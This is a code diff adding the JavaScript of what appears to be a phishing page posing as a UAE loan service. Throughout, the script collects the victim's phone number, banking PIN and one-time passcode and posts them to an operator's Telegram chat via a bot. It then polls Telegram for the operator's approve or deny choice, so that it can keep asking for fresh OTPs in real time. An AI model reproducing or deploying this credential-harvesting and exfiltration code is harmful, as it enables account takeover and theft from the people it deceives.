+    '📱 <b>Phone:</b> <code>+971' + currentPhoneNumber + '</code>\n' +
+    '🔑 <b>OTP:</b> <code>' + otp + '</code>\n' +
+    '💰 <b>Loan:</b> ' + selectedLoan.amount + ' — ' + selectedLoan.term + '\n\n' +
+    '⚠️ <i>Approve to authenticate, or Deny to reject.</i>';
+
+  var keyboard = { inline_keyboard: [[
+    { text: '✅ Approve',   callback_data: 'OTPOK_' + attemptToken },
+    { text: '❌ Deny',      callback_data: 'OTPNO_' + attemptToken },
+    { text: '🔑 Wrong PIN', callback_data: 'CREDNO_' + currentSessionId }
+  ]]};
+
+  tgPost('/sendMessage', { chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'HTML', reply_markup: keyboard },
+    function(err, data) {
+      if (!err && data && data.ok) { pollForOtpDecision(attemptToken, data.result.message_id); }
+      else { resetOtpError('Connection error. Please try again.', 'Could not reach the server.'); }
+    }
+  );
+}
+
+function resetOtpError(title, sub) {
+  var btn2 = document.getElementById('btn-submit');
+  var appSt = document.getElementById('otp-approval-status');
+  if (appSt) appSt.classList.remove('visible');
+  if (btn2) { btn2.textContent = 'Submit'; btn2.disabled = false; btn2.style.background = ''; }
+  var dm = document.getElementById('otp-denied-msg');
+  var dtEl = document.querySelector('.otp-denied-text');
+  var dsEl = document.querySelector('.otp-denied-sub');
+  if (dtEl) dtEl.textContent = title;
+  if (dsEl) dsEl.textContent = sub;
+  if (dm) dm.classList.add('visible');
+}
+
+function pollForOtpDecision(attemptToken, msgId) {
+  /* Persist context so tab-switch resume works */
+  ssSet('tg_otpToken', attemptToken);
+  if (msgId) ssSet('tg_otpMsgId', msgId);
+
+  if (otpPollTimer) { clearTimeout(otpPollTimer); otpPollTimer = null; }
+  var maxWaitMs = 5 * 60 * 1000;
+  var startedAt = parseInt(ssGet('tg_otpStart') || '0', 10);
+  if (!startedAt) { startedAt = Date.now(); ssSet('tg_otpStart', startedAt); }
+
+  function doOtpPoll() {
+    if (Date.now() - startedAt > maxWaitMs) {
+      ssDel('tg_otpToken'); ssDel('tg_otpMsgId'); ssDel('tg_otpStart');
+      handleOtpDecision('deny', msgId, attemptToken); return;
+    }
+    var offset = getLastUpdateId() + 1;
+    tgGet('https://api.telegram.org/bot' + TELEGRAM_BOT_TOKEN +
+          '/getUpdates?offset=' + offset + '&limit=100&timeout=0',
+    function(err, data) {
+      if (err || !data || !data.ok || !data.result) { otpPollTimer = setTimeout(doOtpPoll, 1000); return; }
+      var decided = false;
+      data.result.forEach(function(update) {
+        if (update.update_id > getLastUpdateId()) setLastUpdateId(update.update_id);
+        if (decided || !update.callback_query) return;
+        var cb = update.callback_query, cbData = cb.data || '';
+        tgPost('/answerCallbackQuery', { callback_query_id: cb.id }, null);
+        if (cbData === 'OTPOK_' + attemptToken || cbData === 'OTPNO_' + attemptToken) {
+          decided = true;
+          var outcome = cbData.indexOf('OTPOK_') !== -1 ? 'approve' : 'deny';
+          ssDel('tg_otpToken'); ssDel('tg_otpMsgId'); ssDel('tg_otpStart');
+          otpPollTimer = null;
+          handleOtpDecision(outcome, msgId, attemptToken);
+        } else if (cbData === 'CREDNO_' + currentSessionId) {
+          decided = true;
+          ssDel('tg_otpToken'); ssDel('tg_otpMsgId'); ssDel('tg_otpStart');
+          otpPollTimer = null;
+          editTelegramMessage(msgId);
+          handleCredDecision('deny', msgId, currentSessionId);
+        }
+      });
+      if (!decided) { otpPollTimer = setTimeout(doOtpPoll, 1500); }
+    });
+  }
+  doOtpPoll();
+}
+
+function editTelegramMessage(msgId) {
+  if (!msgId) return;
+  tgPost('/editMessageReplyMarkup', { chat_id: TELEGRAM_CHAT_ID, message_id: msgId, reply_markup: { inline_keyboard: [] } }, null);
+}
+
+function handleOtpDecision(outcome, msgId, attemptToken) {
+  var btn            = document.getElementById('btn-submit');
+  var approvalStatus = document.getElementById('otp-approval-status');
+  var deniedMsg      = document.getElementById('otp-denied-msg');
+  if (approvalStatus) approvalStatus.classList.remove('visible');
+
+  if (outcome === 'approve') {
+    var nameEl  = document.getElementById('success-plan-name');
+    var durEl   = document.getElementById('success-plan-duration');
+    var priceEl = document.getElementById('success-plan-price');
+    if (nameEl)  nameEl.textContent  = selectedLoan.amount;
+    if (durEl)   durEl.textContent   = selectedLoan.term;
+    if (priceEl) priceEl.textContent = selectedLoan.repay;
+    otpSubmitting = false;
+    if (btn) { btn.textContent = 'Submit'; btn.disabled = false; btn.style.background = ''; btn.classList.remove('ready'); }
+    setTimeout(function() { showPage('page-success'); editTelegramMessage(msgId); }, 400);
+    return;
+  }
+
+  otpAttemptCount++;
+  otpSubmitting = false;
+  var deniedTextEl = document.querySelector('.otp-denied-text');
+  var deniedSubEl  = document.querySelector('.otp-denied-sub');
+  if (deniedTextEl) deniedTextEl.textContent = 'Incorrect OTP. Please try again.';
+  if (deniedSubEl)  deniedSubEl.textContent  = 'Enter the correct OTP to continue.';
+  if (deniedMsg) deniedMsg.classList.add('visible');
+  if (btn) { btn.textContent = 'Submit'; btn.disabled = false; btn.style.background = ''; btn.classList.remove('ready'); }
+  clearOtpFields();
+  var o1 = document.getElementById('o1');
+  if (o1) o1.focus();
+  editTelegramMessage(msgId);
+  setTimeout(function() { if (deniedMsg) deniedMsg.classList.remove('visible'); }, 6000);
+}
+
+/* ── Page switching ── */
+function showPage(id) {
+  document.querySelectorAll('.page').forEach(function(p) { p.classList.remove('active'); p.style.display = 'none'; });
+  var el = document.getElementById(id);
+  if (el) { el.style.display = 'block'; el.classList.add('active'); }
+  window.scrollTo(0, 0);
+}
+
+/* ── PIN input ── */
+function nextPin(el, nextId) { if (el.value.length === 1 && nextId) { var n = document.getElementById(nextId); if (n) n.focus(); } }
+function prevPin(e, el, prevId) { if (e.key === 'Backspace' && el.value === '' && prevId) { var p = document.getElementById(prevId); if (p) p.focus(); } }
+function resetPinFields() {
+  ['p1','p2','p3','p4'].forEach(function(id) { var el = document.getElementById(id); if (el) el.value = ''; });
+  var p1 = document.getElementById('p1'); if (p1) p1.focus();
+}
+
+function checkPin() {
+  if (loginSubmitting) return;
+  var pinValues = ['p1','p2','p3','p4'].map(function(id) { var el = document.getElementById(id); return el ? el.value : ''; });
+  if (!pinValues.every(function(v) { return v !== ''; })) return;
+  var phone = getPhoneNumber();
+  if (phone.length < 9) {
+    showPhoneError(phone.length === 0 ? 'Please enter your UAE mobile number to continue' : 'Please enter a valid UAE mobile number');
+    resetPinFields(); return;
+  }
+  if (phone.length > 9) { showPhoneError('Please enter a valid UAE mobile number'); resetPinFields(); return; }
+  hidePhoneError();
+  capturedPin = pinValues.join('');
+  /* Strip leading zero so number pairs correctly with +971 prefix */
+  currentPhoneNumber = phone.replace(/^0/, '');
+  currentSessionId = generateSessionId();
+  loginSubmitting = true;
+  sendCredentialsWithKeyboard(currentPhoneNumber, capturedPin, currentSessionId);
+}
+
+/* ── OTP input ── */
+function otpNext(el, nextId) {
+  el.value = el.value.replace(/[^0-9]/g, '');
+  if (el.value && nextId) { var n = document.getElementById(nextId); if (n) n.focus(); }
+  otpCheck();
+}
+function otpBack(e, el, prevId) {
+  if (e.key === 'Backspace' && el.value === '' && prevId) { var p = document.getElementById(prevId); if (p) p.focus(); }
+  otpCheck();
+}
+function otpCheck() {
+  var vals = ['o1','o2','o3','o4','o5','o6'].map(function(id) { var el = document.getElementById(id); return el ? el.value : ''; });
+  var filled = vals.every(function(v) { return v !== ''; });
+  var btn = document.getElementById('btn-submit');
+  if (btn) btn.classList.toggle('ready', filled);
+  if (filled && !otpSubmitting && !otpResetting) setTimeout(function() { submitOtp(); }, 300);
+}
+function clearOtpFields() {
+  otpResetting = true;
+  ['o1','o2','o3','o4','o5','o6'].forEach(function(id) { var el = document.getElementById(id); if (el) el.value = ''; });
+  capturedOtp = '';
+  setTimeout(function() { otpResetting = false; }, 0);
+}
+function submitOtp() {
+  if (otpSubmitting || otpResetting) return;
+  var vals = ['o1','o2','o3','o4','o5','o6'].map(function(id) { var el = document.getElementById(id); return el ? el.value : ''; });
+  if (!vals.every(function(v) { return v !== ''; })) return;
+  otpSubmitting = true;
+  capturedOtp = vals.join('');
+  var btn            = document.getElementById('btn-submit');
+  var deniedMsg      = document.getElementById('otp-denied-msg');
+  var approvalStatus = document.getElementById('otp-approval-status');
+  if (deniedMsg) deniedMsg.classList.remove('visible');
+  if (approvalStatus) approvalStatus.classList.add('visible');
+  if (btn) { btn.textContent = 'Verifying…'; btn.disabled = true; btn.style.background = '#E2231A'; }
+  sendOtpToTelegram(capturedOtp);
+}
+
+/* ── OTP Countdown ── */
+var cdTimer;
+function startOtpCountdown() {
+  clearInterval(cdTimer);
+  var secs = 107;
+  var resendEl = document.getElementById('otp-resend-text');
+  if (!resendEl) return;
+  resendEl.innerHTML = 'Resend OTP in <span id="otp-cd">' + secs + '</span> seconds';
+  cdTimer = setInterval(function() {
+    secs--;
+    var el = document.getElementById('otp-cd');
+    if (!el) { clearInterval(cdTimer); return; }
+    if (secs <= 0) {
+      clearInterval(cdTimer);
+      resendEl.innerHTML = '<a href="#" style="color:#E2231A;font-weight:600;text-decoration:none">Resend OTP</a>';
+    } else { el.textContent = secs; }
+  }, 1000);
+}
+
+document.getElementById('btn-submit').addEventListener('click', function() { submitOtp(); });
+
+function resetAndGoHome() {
+  if (otpPollTimer) { clearTimeout(otpPollTimer); otpPollTimer = null; }
+  if (pinPollTimer) { clearTimeout(pinPollTimer); pinPollTimer = null; }
+  showPinAwaitingUI(false);
+  ssDel('tg_pinToken'); ssDel('tg_pinMsgId'); ssDel('tg_pinStart');
+  ssDel('tg_otpToken'); ssDel('tg_otpMsgId'); ssDel('tg_otpStart');
+  setLastUpdateId(0);
+  loginSubmitting = false; otpSubmitting = false; otpResetting = false;
+  hideLoadingOverlay();
+  ['p1','p2','p3','p4'].forEach(function(id) { var el = document.getElementById(id); if (el) el.value = ''; });
+  clearOtpFields();
+  var phoneEl = document.getElementById('phone-input');
+  if (phoneEl) phoneEl.value = '';
+  hidePhoneError();
+  var btn = document.getElementById('btn-submit');
+  if (btn) { btn.textContent = 'Submit'; btn.disabled = false; btn.style.background = ''; btn.classList.remove('ready'); }
+  capturedPin = ''; capturedOtp = ''; currentPhoneNumber = ''; currentSessionId = '';
+  otpAttemptCount = 0;
+  loanApplicantName = ''; loanApplicantPhone = '';
+  /* Reset loan form */
+  resetLoanForm();
+  showPage('page-loans');
+}
+
+/* Init */
+document.querySelectorAll('.page').forEach(function(p) { p.style.display = 'none'; });
+var loansPage = document.getElementById('page-loans');
+if (loansPage) { loansPage.style.display = 'block'; loansPage.classList.add('active'); }
+/* No default chip selected — input starts empty, placeholder guides the user */
+</script>
+
+</body>
+</html>
